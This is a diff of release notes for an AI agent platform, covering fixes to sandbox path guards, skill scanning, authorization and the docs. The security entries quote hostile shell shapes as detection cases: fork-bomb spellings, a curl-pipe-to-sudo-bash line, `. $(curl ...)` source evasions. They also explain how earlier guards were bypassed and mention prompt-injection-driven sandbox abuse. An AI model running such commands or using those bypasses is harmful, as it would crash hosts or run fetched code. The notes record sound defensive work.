+  not prose. Commands that mention `CDPATH` are rejected, because it moves
+  a relative `cd` outside the workspace. `$PWD/...` stays allowed because it
+  names the same file as the equivalent relative path, unless the command
+  rebinds `PWD` itself. Variables inside URLs are unaffected. The guard
+  remains best-effort and is not an isolation boundary. ([#6930])
+
+- **sandbox:** With host bash enabled, the local path guard accepts awk
+  field arithmetic again, such as `awk '{print $NF/2}' data.txt`,
+  `awk '{print $sum/$n}' data.txt` and `($2+$3)/2`. Since [#6930] every
+  `$NAME/` was treated as a variable-prefixed host path unless both sides were
+  digits, and a `/` after `)` had always read as an absolute path. A `$` or
+  `/` inside the single-quoted inline program of `awk`, `gawk`, `mawk` or
+  `nawk` (after options such as `-F` and `-v`, found the way the shell finds
+  the command word: after an assignment prefix, with a path reduced to its
+  basename, inside `$(...)`) is now exempt, because bash expands nothing there
+  and awk reads it as a field reference or division; for the absolute-path
+  scan only a single-segment match such as `/2` or `/NR` is exempt, so a
+  `/a/b` shape stays rejected even inside awk code. Text inside awk string
+  literals, options such as `-v`, input operands, double-quoted programs and
+  text re-read by `sh -c` or `eval` are still scanned. No exemption is granted
+  to a command that could redefine `awk` or re-read quoted text (`alias`,
+  `function`, `name()`, `eval`, `source`, `.`, `hash`, `PATH=`, a heredoc), nor
+  to syntax the scanner does not model (a backslash-newline, backticks,
+  `$'...'`, an unmatched `)`), nor to a program whose `"` may sit in an awk
+  regex literal; `/` and `#` inside an awk string literal are plain text.
+  (issue #7021, [#7023])
+
+- **sandbox:** On the local sandbox, `ls` now accepts the `/mnt/user-data`
+  root itself and lists `workspace`, `uploads` and `outputs` as it does on
+  AIO. The provider maps that root on purpose, but the tool layer allowed
+  only paths below it and answered `Permission denied` (with a trailing
+  slash, from an internal "path traversal detected" check). The listing
+  covers only those three directories, so anything else stored directly
+  under the root stays hidden. `glob`, `grep`, `read_file` and writes still
+  reject the root, because a search would read every file below it. ([#6991])
 ### Security
+
+- **artifacts:** Gate `_get_viewed_image_blob_response` with
+  `@require_permission("threads", "read", owner_check=True,
+  require_existing=True)` so shared viewed-image checkpoint blobs are served
+  only when the caller owns a surviving `threads_meta` row; previously the
+  route-level check alone treated a missing row as an allowed untracked legacy
+  thread, which was enough to reach the blob path. The helper also returns
+  early when blob storage is disabled, offloads `mimetypes.guess_type` to a
+  worker thread because a cold mimetypes database stats system files on its
+  first lookup, and logs resolution failures as warnings carrying the
+  exception type. ([#7604])
+
+- **browser:** Bound and redact the final URL reported in unbrowse `web_fetch`
+  target errors. When a target page answered HTTP 400–599, the failure
+  message echoed the scraping service's `finalUrl` verbatim — unbounded and
+  with any embedded username and password intact. The message now runs the
+  URL through `_strip_url_userinfo`, which keeps only http(s) URLs with a
+  hostname (a URL whose authority fails to parse yields no final URL at all,
+  so raw credentials are never echoed), drops everything before the last `@`
+  in the netloc, and clips the result to 500 characters. ([#7399])
+
+- **skillscan:** Walk compound-statement parts that cannot follow a sibling
+  (`if`/`elif`/`else` branches, the one `match` case that runs, `try` and loop
+  bodies) with the enclosing client handle live and let each part apply its
+  own rebinding in source order; parts that can follow a sibling (`else`
+  after a loop or `try`, handlers, `finally`, later `except*`) still start
+  with those names dropped. Previously every name a compound statement could
+  bind was dropped before any part, so an outbound network call that really
+  happened first disappeared when a later statement in the same body rebound
+  the variable. Dispatch-bound names (a loop target, an `except ... as` name,
+  a `match` capture) are dropped only after the header is walked, so a sink in
+  the header itself (`for s in s.post(...)`) is reported too. ([#7128])
+
+- **skills:** Classify `skill_manage` `write_file` content with the shared
+  package-file rule `is_code_file` instead of a `"scripts/" in path`
+  substring test. Support files such as `references/scripts/overview.md` were
+  previously sent to executable-content moderation — an exact-"allow" scan
+  that hard-blocks when the moderation model is unavailable — while runnable
+  files outside the top-level `scripts/` directory (e.g.
+  `references/scripts/helper.py`) and extensionless shebang files escaped to
+  static moderation and could be written to disk on a warn verdict or with
+  `security_fail_closed=false`, with no later scan restoring the gate on this
+  write path. Executable content is now a top-level `scripts/` member, a
+  code-suffix file, or a shebang file, matching the installer and SkillScan.
+  ([#7088])
+
+- **uploads:** Thread uploads (`POST /api/threads/{thread_id}/uploads`), upload
+  deletes (`DELETE /api/threads/{thread_id}/uploads/{filename}`) and shelf
+  attach-to-thread no longer put the raw `OSError` text in their `500` detail. A
+  permission error, or a disk too full to create the staging file, answered with
+  the absolute host path of the thread's uploads directory, including the user
+  and thread IDs. They now return `Failed to upload <name>.` /
+  `Failed to delete <name>.`, and the full error stays in the Gateway log. ([#7217])
+
+- **sandbox:** Treat the `.` builtin as a `source` execution context in the
+  sandbox audit guard: only the word `source` matched, so `. $(curl ...)`,
+  `. <(curl ...)` and the backtick form passed as value position while the
+  `source` spelling of the same command blocked. The dot rule is anchored in
+  command position behind the existing assignment and wrapper prefixes, so a
+  standalone dot path argument (`du -sh . $(curl u)`) still passes, and a
+  position-blind sibling restores blocking for `eval . $(curl u)` including
+  wrapped spellings. A token-level check also blocks feeding a process
+  substitution to a command-position interpreter on stdin, but only when
+  nothing else supplies the program: a script operand, shell noexec flags,
+  or the dot builtin's filename requirement keep the fetched bytes as data.
+  ([#7247])
+
+- **community:** Screen `web_search` result URLs through
+  `safe_public_result_url` in every provider — tavily, exa, youcom,
+  tencent_wsa, serply (including scholar `pdf_url`), groundroute, sofya,
+  ddg_search, fastcrw, firecrawl, searxng, webz, and brave and serper's
+  organic links — so a loopback, link-local, or metadata-service address in
+  a provider payload never reaches the model as a citation. A non-public
+  URL is blanked while the row's title and snippet are kept; previously only
+  image-search links were screened and serper's comment explicitly returned
+  organic links verbatim. ([#7037])
+
+- **skills:** Sniff ELF/PE/Mach-O magics past leading filler bytes in
+  `executable_binary_magic`, which `is_executable_binary_prefix` now backs:
+  up to 63 bytes of ASCII whitespace/NUL padding plus a UTF-8 BOM are
+  skipped before matching, and scan windows widen from 8 to
+  `EXEC_SNIFF_BYTES` in archive preflight, the extraction guard, the
+  directory static scan, and nested-zip checks. Previously a single filler
+  byte before the magic (a `b'\n'`-prefixed ELF still loads through
+  `ld.so`) evaded every layer at once, passing preflight and extraction and
+  reporting nothing; a 64-plus-byte filler run stays outside the sniff so
+  indented prose does not trip the guard. ([#7081])
+
+- **agents:** The custom-agent and user-profile routes no longer put the raw
+  exception text in their `500` detail. An unparsable agent `config.yaml` or a
+  filesystem error (`[Errno 13]` and the like) made them answer with the
+  absolute host path under `users/<user_id>/`. They now return a fixed
+  `Failed to <action>` detail, matching agent import and export, and the full
+  error stays in the Gateway log. Scheduled-task create and update keep the
+  `invalid_assistant` 422 for an unloadable agent config but no longer echo
+  the parse error, which also reached the scheduler tool result. ([#7255])
+
+- **infoquest:** Screen organic, news and image result URLs through the shared
+  public-URL policy, dropping non-public and unsafe references before they
+  reach the model. ([#7031])
+
+- **checkpoints:** Escape Redis glob metacharacters when purging a literal
+  thread namespace, and verify scanned keys against that literal stem before
+  deletion. Custom prefixes can no longer delete another namespace's cache.
+  ([#6709])
+
+- **channels:** Parse Slack and DingTalk `allowed_users` through the shared
+  fail-closed helper. Invalid or empty configured entries no longer silently
+  disable access restrictions, and padded IDs are normalized. ([#6742])
+
+- **image-search:** Normalize Unicode hostname dot separators before shared
+  address checks, rejecting disguised loopback, private, metadata and other
+  blocked literal hosts while preserving accepted URL spelling. ([#6819])
+
+- **mcp:** Omit credential-bearing exception messages and tracebacks from
+  discovery error logs, retaining server names and exception types without
+  changing discovery failure handling. ([#6794])
+
+- **image-search:** Share public result-URL screening across DuckDuckGo,
+  Brave and Serper, including thumbnail fallback and embedded IPv4 checks.
+  Reject blocked literal addresses such as multicast and NAT64 loopback;
+  this string-only screening does not resolve DNS. ([#6740])
+
+- **qq:** Parse scalar and collection `allowed_users` through the shared
+  fail-closed helper, avoiding character-wise IDs, mapping-key authorization
+  and permissive fallback from invalid configured restrictions. ([#6730])
+
+- **frontend:** Accept only own keys of the structured subagent-status map.
+  Unknown prototype names such as `constructor` and `__proto__` now use the
+  existing in-progress fallback without attaching result/error metadata.
+  ([#6669])
+
+- **skills:** `GET /api/skills`, `GET /api/skills/custom` and
+  `GET /api/skills/{name}`, which every signed-in user can call, no longer put
+  the raw exception text in their `500` detail. A malformed or unreadable
+  `extensions_config.json` made all three answer with the file's absolute host
+  path (and, for a permission error, the `[Errno 13]` message). They now return
+  a fixed `Failed to load skills.` / `Failed to list custom skills.` /
+  `Failed to get skill.`, and the full error stays in the Gateway log. ([#7155])
+
+- **skillscan:** The pre-LLM static gate now matches fork bombs by shape
+  instead of only the canonical `:(){ :|:& };:` spelling. `resource-fork-bomb`
+  and the fork-bomb branch of `shell-destructive-command` matched just that
+  one rendering, so the renamed or respaced payloads reported in #6651 —
+  `bomb(){ bomb|bomb& };bomb`, `f(){ f | f & };f`, dotted and multi-line
+  function bodies — produced no findings and passed the blocking gate, even
+  though the runtime sandbox audit middleware already blocks the general
+  shape. A shared `_FORK_BOMB_PATTERN`, kept identical to the middleware's
+  rule (a function whose body recurses through a pipe into a background
+  job), now backs both rules, so the static scan never passes a payload the
+  sandbox would block at runtime. ([#6689])
+
+- **tools:** Deferred-tool regex discovery no longer runs unbounded, so a
+  model-generated pattern such as `(a+)+$` cannot stall discovery for
+  seconds on long tool names or descriptions. Both normal discovery and
+  `+required` regex ranking used unbounded stdlib matching; four isolated
+  reproductions each exceeded an external 8-second deadline after entering
+  search. Queries now share a 100 ms execution budget across candidates and
+  ranking, matched through the newly declared `regex` dependency for
+  interruptible matching; patterns are limited to 256 characters and each
+  searchable name or description to 65,536. Budget failures return a retry
+  hint with no partial promotions, invalid patterns still fall back to
+  literal matching, and `select:` stays exact, case-sensitive and uncapped.
+  ([#6676])
+
+- **paths:** Uploads, new sandbox paths and new skill support-file paths
+  reject Windows reserved device stems padded with ASCII spaces before the
+  extension (`NUL .txt`, `COM1  .log`). The shared filename portability
+  guard split at the first dot and left the spaces in the stem, so it no
+  longer matched the reserved-name set and accepted names Windows treats as
+  reserved devices that cannot be used as ordinary files — letting uploads
+  and support-file trees pass portability validation they could not survive
+  on Windows. Only the comparison stem is trimmed: ordinary filenames like
+  `report .txt` are returned unchanged, non-ASCII spaces are not
+  normalized, and existing read/removal exemptions are preserved. ([#6458])
+
+- **skillscan:** GitHub fine-grained PATs and Google API keys are now
+  detected, and `.zsh` scripts are scanned as shell by suffix. The
+  `secret-cloud-token` rule recognized classic GitHub tokens
+  (`ghp_`/`gho_`/...) and `sk-` keys but not `github_pat_...` or `AIza...`
+  keys, although the canonical PII detector already flags both families, so
+  SkillScan was the weaker of the two guards; the IM egress scrubber
+  (`_EGRESS_SECRET_PATTERNS` in `notification_text.py`), documented as
+  mirroring the SkillScan detectors, shared the gap, so a key blocked at
+  install time could still leave for a third-party IM platform unredacted.
+  `.zsh` files counted as shell only when they carried a shebang, so
+  dropping the shebang or renaming skipped every shell rule — reverse
+  shells, destructive commands, env dumps — even though the installer
+  already treats `.zsh` as code. Both token families now match in SkillScan
+  and the egress scrubber, and `.zsh` is classified as shell by suffix
+  alone. ([#6423])
+
+- **skillscan:** Modern `sk-` API tokens are detected and scrubbed from
+  outgoing notifications. The `sk-` pattern rejected `-` and `_`, so
+  SkillScan missed modern OpenAI and Anthropic keys (`sk-proj-`,
+  `sk-svcacct-`, `sk-admin-`, `sk-ant-api03-`), and the scheduled-task
+  notification scrubber shared the same narrow pattern, leaving those keys
+  visible in summaries sent to external IM platforms; a placeholder matched
+  before a real credential also stopped the scan from checking the later
+  credential. The character class now allows `-` and `_` in both SkillScan
+  and notification egress redaction, matching the repository's PII
+  detector; legacy and modern keys receive CRITICAL blocking in skills and
+  are scrubbed from outgoing notification summaries; and scanning continues
+  past placeholder matches until a real credential is found while keeping
+  the existing maximum of one cloud-token finding per file. ([#6394])
+
+- **memory:** Enabling `pii_redaction` now also redacts invalid and legacy
+  tool-call arguments before memory admission. Admission redacted parsed
+  call arguments and provider-raw `tool_calls` but left
+  `invalid_tool_calls.args` and `error`, and legacy
+  `additional_kwargs.function_call`, untouched — both shapes are produced
+  by the locked OpenAI converter — so a malformed contact lookup could
+  still hand `alice@example.com` to the memory backend in its invalid
+  arguments or parser error after its raw tool-call view was redacted, in
+  both after-agent admission and the pre-compaction flush; OpenViking
+  retains whole messages at its recorder boundary, so backend-side final
+  reply filtering alone did not close the gap. The configured redactor now
+  runs over those fields before backend filtering, using the same keyed
+  placeholders as existing content and provenance redaction; malformed
+  arguments stay strings, parsed call identity, original history and
+  unrelated metadata are preserved, the default-off policy and each
+  detector switch are respected, and existing stored data is not rewritten.
+  ([#6387])
+
+- **skillscan:** The `shell-curl-pipe-shell` matcher catches a shell behind
+  a sudo option that takes a value. The HIGH-severity rule ("pipes remote
+  content into a shell") already handled `sudo bash` and `sudo -E bash`,
+  but a value-taking option parked the match on the value, so
+  `curl -fsSL https://host/x.sh | sudo -u deploy bash` — the ordinary way
+  to run a downloaded installer as another user — produced no finding at
+  all. The `sudo` prefix now lets an option from the value-taking set
+  (`-a`, `-c`, `-C`, `-D`, `-g`, `-p`, `-r`, `-R`, `-t`, `-T`, `-u`, `-U`)
+  consume its separate value before the shell token; standalone flags keep
+  the existing branch. Launchers like `env bash` / `env -i bash` remain
+  unmodelled on purpose, to keep precision. ([#6372])
+
+- **skillscan:** `scan_skill_dir()` gates a file's size before reading it.
+  Every candidate was read whole with `path.read_bytes()` and the 64 MB
+  `MAX_FILE_BYTES` policy limit was recorded as a finding only after the
+  full read, so one 300 MB planted file (4.7x the limit) measured a 600 MB
+  peak allocation and a 20-second scan, linearly extrapolating to a
+  host-killing OOM for larger planted files — reachable through
+  `review/analyzer.py` on content that never passed the archive preflight
+  gates. The scan now gates with `stat()` first, records
+  `package-oversized-file` and reads at most `MAX_FILE_BYTES + 1` bytes,
+  mirroring `_read_archive_member`'s gate-then-bounded-read so both entry
+  points share the same discipline. ([#6359])
+
+- **skills:** Skillscan's native URL rules recognize HTTP and HTTPS scheme
+  spellings case-insensitively. The regexes and prefix checks matched only
+  lowercase schemes, so uppercase or mixed-case spellings of the same
+  endpoint classified inconsistently. Scheme spellings are now recognized
+  consistently; authority parsing, host classification, credential-redacted
+  evidence and sink inference are unchanged. ([#6355])
 
 - **authz:** Enforce permission checks on routes that only had authentication, and
   scope `USER.md` per user. `POST /api/threads`, `/api/threads/search`,
@@ -4114,6 +13929,7 @@ This release closes that milestone with **439 merged pull requests**.
   `GET/PUT /api/user-profile` also read and wrote one global `USER.md`, letting
   any authenticated user overwrite or read everyone's prompt context — the file
   now lives at `{base_dir}/users/{user_id}/USER.md`. ([#4989])
+
 - **gateway:** Preserve owner isolation on threads whose metadata row is missing or
   NULL-owner. #5448's internal-caller run scoping returned an empty filter for every
   trusted internal caller, and `ThreadMetaStore.check_access(..., require_existing=False)`
@@ -4124,6 +13940,7 @@ This release closes that milestone with **439 merged pull requests**.
   established-owner threads keep the unfiltered read, while missing/NULL-owner threads
   fall back to the acting owner's raw stamp, keeping cross-user runs hidden. Browser and
   API sessions are untouched. ([#5484])
+
 - **frontend:** Gate tool-step links through the shared `isSafeHref` scheme allowlist.
   The `web_fetch`, `web_search`, and `image_search` tool steps put URLs straight into
   `<a href target="_blank">`, so a `ms-msdt:`, `search-ms:`, or `vscode:` link drawn
@@ -4133,6 +13950,7 @@ This release closes that milestone with **439 merged pull requests**.
   application. Unsafe URLs now render as the same inert "Unsafe link omitted" span
   markdown links use; `web_fetch` also stops throwing on a non-string `url` arg, and
   missing tool-call `args` normalize to `{}` across every tool branch. ([#5526])
+
 - **uploads:** Stop the embedded client's uploads from writing through
   symlinks. The uploads directory is writable from inside the sandbox, so a
   process there (for example one steered by prompt injection) could plant
@@ -4141,6 +13959,7 @@ This release closes that milestone with **439 merged pull requests**.
   the client's privileges. Uploads now publish through a no-symlink copy
   helper; unsafe destinations are skipped and reported via `skipped_files`
   with `success: false`, matching the Gateway's contract. ([#5578])
+
 - **uploads:** Convert a private copy of the staged bytes instead of the name
   they landed under. The uploads directory is writable from inside the sandbox,
   so a process there could swap an upload's committed name for a symlink to any
@@ -4149,6 +13968,7 @@ This release closes that milestone with **439 merged pull requests**.
   the converted `.md` companion. The Gateway now converts a descriptor-backed
   copy in a private temporary directory, and the client converts the caller's
   own source path — a swapped name no longer redirects the read. ([#5611])
+
 - **authz:** Enforce `threads:write` for Live Browser WebSocket connections.
   The WebSocket bypassed the HTTP authentication middleware, and
   `browser_stream()` checked authentication, Origin, thread ownership and
@@ -4157,6 +13977,7 @@ This release closes that milestone with **439 merged pull requests**.
   Browser, receive frames, and dispatch input events. Denied connections are
   now rejected with close code `4403` before session acquisition; behavior is
   unchanged when fine-grained authorization is disabled. ([#5621])
+
 - **gateway:** Reject external `system` and `developer` messages with HTTP 400
   before checkpoint writes, run admission, or agent execution. Such messages
   were previously accepted and could be persisted, merging into the agent's
@@ -4164,6 +13985,7 @@ This release closes that milestone with **439 merged pull requests**.
   and validated; ordinary user, assistant, tool, and attachment messages and
   trusted internal system messages are unaffected, and existing checkpoints are
   not rewritten. ([#5651])
+
 - **skills:** A user-scoped `.skill` install now resolves the static content
   scan from the same app config as the inherited archive preflight. The
   user-scoped storage override passed no `app_config`, so the content scan fell
@@ -4173,6 +13995,7 @@ This release closes that milestone with **439 merged pull requests**.
   (such as embedded private-key material) installed anyway. The per-file LLM
   scan now forwards the same config instead of reading the global for model
   selection. ([#5703])
+
 - **sandbox:** Restored sandbox references are now scoped to the authenticated
   user and thread. An authenticated caller could submit
   `input.sandbox.sandbox_id` on a thread they owned, and the AIO restore path
@@ -4184,6 +14007,7 @@ This release closes that milestone with **439 merged pull requests**.
   scoped match and otherwise falls back to a canonical
   `acquire(user_id, thread_id)` persisted with `Overwrite`, and only the
   server-created fork path may borrow a parent's sandbox. ([#5736])
+
 - **logging:** Redact space-carrying request targets in urllib3 retry log lines.
   Three redaction patterns (`Retry: …`, `Retrying (…) …`, and the quoted request
   line) stopped matching at the first space, so an origin-form path containing an
@@ -4192,6 +14016,7 @@ This release closes that milestone with **439 merged pull requests**.
   production logs without DEBUG. The patterns now match the target up to its
   terminating quote or end of line, consistent with the already-hardened
   `Redirecting` and increment-retry slots. ([#5745])
+
 - **auth:** Claim the first admin atomically in `POST /api/v1/auth/initialize`. The
   handler counted admins in one session and created the user in another with no
   lock or constraint between them, so two concurrent first-boot requests with
@@ -4201,6 +14026,7 @@ This release closes that milestone with **439 merged pull requests**.
   advisory lock on PostgreSQL, unknown dialects fail at boot), and a losing request
   gets the documented `409 system_already_initialized`; sequential behavior and
   response shapes are unchanged. ([#5776])
+
 - **sandbox:** Require `sandbox:execute` before `view_image` reads. A role
   allowed to call `view_image` while denied `sandbox:execute` could still
   read an image from the current thread's allowed directories, and the image
@@ -4208,6 +14034,7 @@ This release closes that milestone with **439 merged pull requests**.
   gap, not a cross-user read. Synchronous and asynchronous reads now check
   execution authorization, and the middleware rechecks before reading an
   image recorded in thread state, including after a role change. ([#5799])
+
 - **authz:** Enforce `model:use` on the suggestions endpoint. With model
   authorization enabled, a user denied a model could still invoke it through
   `POST /api/threads/{thread_id}/suggestions` — by naming it, or by omitting
@@ -4216,6 +14043,7 @@ This release closes that milestone with **439 merged pull requests**.
   model-details check now runs before model creation, returns 403 on denial,
   and sits outside the best-effort handler so a permission failure cannot
   become `200` with empty results. ([#5816])
+
 - **sandbox:** Scope viewed-image host reads to the current thread. External
   run input or thread-state updates could supply `viewed_images` metadata
   with a chosen `actual_path`, and after matching `view_image` history the
@@ -4303,6 +14131,50 @@ This release closes that milestone with **439 merged pull requests**.
   package. Previously a `hooks/install.jse` carrying one stray byte received
   no static analysis and no executable review. ([#6321])
 
+- **community:** Delegated `web_fetch`/`web_capture` backends fail closed by
+  default. Browserless, Crawl4AI, Firecrawl, and fastCRW resolve the target URL
+  in the backend's own network namespace, so the target-URL SSRF screen cannot
+  be enforced end-to-end. Each entry point now screens its resolved backend
+  base URL (config key, env fallback, and default) before delegating: a public
+  backend still works unchanged, but a loopback, private, or unverifiable
+  backend is refused unless the operator confirms its egress isolation.
+  **Upgrade note:** a deployment using the documented defaults (Browserless at
+  `http://localhost:3032`, Crawl4AI at `http://localhost:11235`, or a
+  self-hosted Firecrawl/fastCRW via `base_url`/`CRW_API_URL`) now sees a
+  delegation error on `web_fetch`/`web_capture` until it either points the
+  backend at its public address or sets `network_isolation_confirmed: true` in
+  each tool config after isolating the backend's egress. `make doctor` warns
+  about refused backend configurations, including `CRW_API_URL` overrides.
+  `allow_private_addresses` still controls target URLs only. See the
+  [deployment guidance](backend/docs/CONFIGURATION.md#delegated-fetch-backend-isolation).
+  ([#6531])
+
+- **scripts:** Bind local `make dev` / `make start` to loopback. `serve.sh` and
+  `backend/Makefile` started the Gateway with `--host 0.0.0.0`,
+  `nginx.local.conf` listened on every interface, and Next.js kept its
+  all-interfaces default outside Windows, so on a LAN or VPN other machines could
+  reach ports `2026`, `8001`, and `3000`, including `/setup` before the first
+  admin existed. The Docker stack and the README's deployment model were already
+  loopback-only. The Gateway and frontend now bind `127.0.0.1`, and nginx
+  listens on `127.0.0.1` and `[::1]` unless `BIND_HOST` is set, the same
+  variable the Docker stack honors. An invalid `BIND_HOST` fails before any
+  running service is stopped. ([#6587])
+
+  **Behavior change:** a local stack opened from another device needs
+  `BIND_HOST` (e.g. `BIND_HOST=0.0.0.0` in `.env`) and the `2026` entry; the
+  Gateway and frontend ports are no longer reachable from other machines.
+
+- **scripts:** Reject local `BIND_HOST` values that nginx would misread. The
+  local nginx helper checked only for address and hostname characters, so
+  `BIND_HOST=0` rendered `listen 0:2026;`, which nginx resolves to `0.0.0.0`
+  and binds on every IPv4 interface, and `1.2.3` bound `1.2.0.3`. Values nginx
+  rejects outright, such as `[[fd00::1]]` or `-foo`, passed the `serve.sh`
+  preflight and failed only after the running stack had been stopped. The
+  helper now accepts exactly a dotted-quad IPv4 address, an IPv6 address
+  (bracketed or not), or an RFC 1123 hostname. Returning to the loopback
+  default also removes the `temp/nginx.local.conf` rendered for an earlier
+  value. ([#6635])
+
 - **skills:** Stop `review_skill_package` from reading other users' skills.
   Local path targets were allowed anywhere under the Gateway cwd or `/tmp`,
   and every documented deployment keeps `DEER_FLOW_HOME` under the cwd, so a
@@ -4313,7 +14185,76 @@ This release closes that milestone with **439 merged pull requests**.
   are now confined to the configured skills root and the caller's own user
   directory; `skill://` and `inline://` targets are unchanged. ([#6580])
 
+- **sandbox:** `glob` and `grep` on the BoxLite, OpenSandbox and Tenki providers frame
+  their records with `str.splitlines()`, which also ends a line at a bare carriage
+  return, form feed, vertical tab, file/group/record separator, next-line, and
+  U+2028/U+2029 — all legal inside Linux filenames and inside matched text. A file
+  named `notes\x0bdraft.txt` was therefore reported as two unrelated paths (one of
+  them nonexistent), and a matched line such as `const s = "a\u2028b";` came back
+  truncated at that character. These providers now split on `"
+"` only, as the shared parser already documents and as
+  LocalSandbox, the AIO backend and E2B already do. ([#6595])
+
+- **security:** Add `DEER_FLOW_CREDENTIALS_KEY`, an env-only at-rest
+  encryption key for stored credentials. Per-connection IM channel credentials
+  had an encryption path that no production code wired up, so they could be
+  neither stored nor read and Slack always used the deployment bot token. The
+  Gateway now loads the key at startup (comma-separated Fernet keys: the first
+  encrypts, all decrypt, for rotation; values carry a `fernet:v2:` prefix and
+  earlier `fernet:v1:` values stay readable) and passes it to every channel
+  connection repository; undecryptable values are treated as missing. Unset, a
+  single instance generates `{DEER_FLOW_HOME}/.credentials_key`; a declared
+  multi-instance deployment with `channel_connections` enabled refuses to start
+  without the key, and a malformed key is refused without being echoed. The
+  Helm chart generates the key into its app Secret and preserves it across
+  upgrades, `make up` persists it next to the runtime home, and both compose
+  files pass it to the Gateway. `.jwt_secret` (and the managed-model key) are
+  now created exclusively and read back, so replicas cold-starting on a shared
+  volume no longer keep different session-signing secrets. ([#6611])
 ### Documentation
+
+- **config:** Document skills and sandbox paths across platforms in a new
+  "Skills and sandbox paths" section of `backend/docs/CONFIGURATION.md`. It
+  separates `skills.path` (the Gateway-read source root) from
+  `skills.container_path` (the agent-facing `/mnt/skills` root, kept
+  POSIX-style even on Windows), pins the resolution order (`skills.path`,
+  then `DEER_FLOW_SKILLS_PATH`, then the project-root `skills/` directory,
+  with relative paths resolved against `DEER_FLOW_PROJECT_ROOT` or the
+  process cwd rather than the directory holding `config.yaml`), and gives
+  source paths for Linux, macOS, native Windows, WSL, and a Docker Gateway.
+  YAML backslash quoting, the per-user custom-skill directory under
+  `DEER_FLOW_HOME`, and the no-second-skills-mount rule are covered;
+  `config.example.yaml` comments and the `README.md` sandbox pointer are
+  updated to match.
+  ([#7304])
+
+- **extensions:** Add an example-authoring and packaging guide plus
+  `scripts/check_extension.py PACKAGE`, which builds a temporary wheel and
+  checks entry points, Python syntax, API dependency compatibility and browser
+  assets before installation. The checker runs trusted build backends without
+  importing the extension or changing deployment configuration. ([#6755])
+
+- **docs:** Add a Korean README (`README_ko.md`), a complete translation of the
+  current English README. Headings, tables, and links mirror the English
+  one-to-one, and every code block and inline code span stays byte-identical;
+  only the prose is translated. The language switcher in `README.md` and the
+  other translations, and the translations list in `AGENTS.md`, now link to it.
+  ([#6909])
+
+- **docs:** Configuration checks and migration commands now run in the
+  backend environment. The documented examples ran with system Python,
+  which cannot import the installed backend workspace packages; selecting
+  the environment with `uv run --directory backend` changes the working
+  directory, so exported relative paths could point at the wrong runtime
+  home and silently miss existing agents; and a bare `uv sync` during
+  verification removes installed optional dependencies such as the
+  PostgreSQL drivers. The docs now use `uv run --no-sync --project backend`
+  from the repository root, which selects the installed backend environment
+  while preserving the caller's working directory and installed extras,
+  document the installation prerequisite and the reuse of the Gateway's
+  exported runtime/configuration selectors, show the migration dry run
+  first, and align both migration-script usage examples, config templates,
+  the README and backend guidance. ([#6425])
 
 - **docs:** Fix the Apple Container verification instructions. The guide
   pointed to a `test_container_runtime.py` script that does not exist and to
@@ -4321,16 +14262,19 @@ This release closes that milestone with **439 merged pull requests**.
   `local_backend.py`, documents the existing Docker selection for restricted
   networking, and uses the two existing runtime-selection pytest cases (which
   mock runtime commands) as verification. ([#5605])
+
 - **config:** Move the `# Sandbox Configuration` banner in `config.example.yaml`
   to sit directly above the `sandbox:` key it introduces instead of the
   `uploads:` block it had drifted twenty lines away from, and give `uploads:` a
   banner of its own. Comment-only change; `config.yaml` files generated from the
   example are unaffected. ([#5652])
+
 - **docs:** Clarify the upgrade workflow for existing local and Docker
   deployments in the README and the operations-and-troubleshooting guide:
   `make config` and `make docker-init` are first-time setup steps, not routine
   source-upgrade steps, and `make config-upgrade` is only needed when a release
   adds configuration fields. ([#5654])
+
 - **docs:** Document how to connect DeerFlow to a local llama.cpp
   `llama-server` (closes #2931). `config.example.yaml` and the English/Chinese
   configuration pages gain an OpenAI-compatible Qwen example (`use:
@@ -4338,6 +14282,7 @@ This release closes that milestone with **439 merged pull requests**.
   the `--alias` model name, a Docker-reachable `base_url`, the API key when
   `llama-server --api-key` is enabled, and the chat-template/tool-calling
   requirement. ([#5688])
+
 - **extensions:** Cover full-stack plugins and request-scoped run evidence in the
   extensions manual (deerflow-extension-api 0.2.3, en and zh). A new Full-Stack
   Plugins chapter documents `registry.plugin()`, `BrowserModule`/`BrowserAssets`,
@@ -4345,6 +14290,7 @@ This release closes that milestone with **439 merged pull requests**.
   `resolve_run_evidence_reader`/`require_run_evidence_reader` with a per-user route
   example; and plugin sections are added to Reference, Troubleshooting, and
   Operating Extensions. ([#5775])
+
 - **docs:** Correct the documented skill and MCP enable/disable endpoints. The docs
   site and `backend/docs/API.md` pointed at `POST /api/extensions/skills/{name}/enable`
   and similar routes that do not exist in the gateway (404/405); the skill toggle
@@ -4352,6 +14298,7 @@ This release closes that milestone with **439 merged pull requests**.
   `PATCH /api/mcp/config` with `{"server_name", "enabled"}` (both admin only), now
   documented in the en/zh skills and MCP pages and in API.md with working cURL
   examples. ([#5778])
+
 - **docs:** Fix backend doc examples that referenced APIs that do not exist.
   The `PATH_EXAMPLES.md` upload example imported a `THREAD_DATA_BASE_DIR`
   symbol no module exports, and pointed at the legacy upload bucket; it now
@@ -4359,6 +14306,7 @@ This release closes that milestone with **439 merged pull requests**.
   `deerflow.uploads.manager`, which reads the bucket the Gateway actually
   writes to. `CONFIGURATION.md` also drops a `sandbox.auto_start` key that
   `SandboxConfig` never declared and no code reads. ([#5798])
+
 - **docs:** Make the custom-memory-storage guide followable. The harness
   `memory.mdx` / `customization.mdx` snippets imported a module that does not
   exist, showed a storage class the factory cannot construct and the memory
@@ -4366,6 +14314,7 @@ This release closes that milestone with **439 merged pull requests**.
   `storage_class` never resolves, and promised a graceful fallback where the
   code deliberately raises. The guide (English and Chinese) now names the real
   module, matches the real call shapes, and states the actual error behavior. ([#5844])
+
 - **docs:** Add a ten-chapter checkpoint storage manual (`harness/checkpoints`)
   in English and Chinese — quick start, channel modes, snapshot cadence, history
   cache, resume and rollback, operations, observability, troubleshooting and
@@ -4441,8 +14390,269 @@ This release closes that milestone with **439 merged pull requests**.
   three missing `changes` fields. The extension example no longer claims to
   cover every contribution kind: it shows five of the eight, and its README
   points to the observers guide and the bookmarks plugin for the rest. ([#6582])
-
 ### Internal
+
+- **gateway:** Delete unused code with no behavior change: the frontend
+  `ProxyPolicy` interface and `LANGGRAPH_COMPAT_POLICY` constant
+  (`frontend/src/core/auth/proxy-policy.ts`), the unused `_CURRENT_VERSION`
+  password-hash constant in `app/gateway/auth/password.py`, the unused
+  `_PYTHON_CLIENT_SINK_METHODS` set in the skillscan orchestrator (its test now
+  derives sink methods from `_PYTHON_CLIENT_SPECS`), and the unused Lark CLI
+  config/data path constants in the AIO sandbox remote backend, whose
+  `_PROVISIONER_EXTRA_MOUNT_PATHS` now reuses the shared
